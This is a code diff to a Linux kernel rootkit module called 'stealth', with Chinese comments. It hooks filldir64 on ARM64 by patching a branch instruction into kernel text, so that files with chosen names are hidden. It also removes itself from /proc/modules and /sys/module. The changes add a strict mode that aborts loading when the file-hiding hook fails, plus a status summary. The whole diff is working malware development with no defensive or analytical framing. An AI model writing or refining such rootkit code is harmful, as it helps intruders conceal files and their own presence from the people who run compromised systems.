@@ -17,6 +17,10 @@ static char *hide_names = "stealth,linyu";
 module_param(hide_names, charp, 0644);
 MODULE_PARM_DESC(hide_names, "逗号分隔的要隐藏的名字");
 
+static bool strict = true;
+module_param(strict, bool, 0644);
+MODULE_PARM_DESC(strict, "true=核心功能失败就拒绝加载（默认）");
+
 static char *hide_list[MAX_HIDE];
 static int hide_count;
 
@@ -64,6 +68,8 @@ static patch_fn_t do_patch;
 static void *filldir_addr;
 static u32 saved_insn;
 static bool hooked;
+static bool self_hidden;
+static char status_buf[256];
 
 static int install_filldir_hook(void)
 {
@@ -72,19 +78,19 @@ static int install_filldir_hook(void)
 
     filldir_addr = (void *)ksym("filldir64");
     if (!filldir_addr) {
-        pr_info("stealth: filldir64 未找到，降级（只做模块隐藏）\n");
+        pr_err("stealth: [FAIL] filldir64 未找到 —— 文件隐藏不可用\n");
         return -ENOENT;
     }
 
     do_patch = (patch_fn_t)ksym("aarch64_insn_patch_text_nosync");
     if (!do_patch) {
-        pr_info("stealth: patch 接口未找到，降级\n");
+        pr_err("stealth: [FAIL] patch 接口未找到 —— 文件隐藏不可用\n");
         return -ENOENT;
     }
 
     delta = (long)my_filldir64 - (long)filldir_addr;
     if (delta > 0x07FFFFFC || delta < -0x08000000) {
-        pr_info("stealth: 跳转距离超限 %ld，降级\n", delta);
+        pr_err("stealth: [FAIL] 跳转距离超限 %ld —— 文件隐藏不可用\n", delta);
         return -ERANGE;
     }
 
@@ -93,11 +99,11 @@ static int install_filldir_hook(void)
     br = 0x14000000u | (((u32)(delta >> 2)) & 0x03FFFFFFu);
 
     if (do_patch(filldir_addr, &br, 1) != 0) {
-        pr_info("stealth: patch 失败\n");
+        pr_err("stealth: [FAIL] patch 失败 —— 文件隐藏不可用\n");
         return -EIO;
     }
     hooked = true;
-    pr_info("stealth: filldir64 hook 已装 @%px\n", filldir_addr);
+    pr_info("stealth: [OK] filldir64 hook @%px\n", filldir_addr);
     return 0;
 }
 
@@ -111,7 +117,6 @@ static void remove_filldir_hook(void)
 }
 
 /* 模块自隐藏：从 /proc/modules 和 /sys/module 摘掉 */
-static bool self_hidden;
 
 static void hide_self(void)
 {
@@ -126,7 +131,7 @@ static void hide_self(void)
 static int __init stealth_init(void)
 {
     char *p, *tok;
-    int i;
+    int i, ret;
 
     pr_info("stealth: 初始化，目标内核 %s\n", UTS_RELEASE);
 
@@ -143,8 +148,23 @@ static int __init stealth_init(void)
     for (i = 0; i < hide_count; i++)
         pr_info("stealth:   [%d] %s\n", i, hide_list[i]);
 
-    install_filldir_hook();
+    ret = install_filldir_hook();
+    if (ret && strict) {
+        pr_err("stealth: [ABORT] 核心功能失败且 strict=true，拒绝加载\n");
+        return ret;
+    }
+
     hide_self();
+
+    /* 汇总状态 */
+    snprintf(status_buf, sizeof(status_buf),
+             "filldir_hook=%s self_hidden=%s strict=%s",
+             hooked ? "ok" : "FAILED",
+             self_hidden ? "ok" : "FAILED",
+             strict ? "on" : "off");
+    pr_info("stealth: 状态 %s\n", status_buf);
+    if (!hooked)
+        pr_err("stealth: 警告 —— 文件隐藏未生效，只有模块隐藏\n");
     return 0;
 }
 
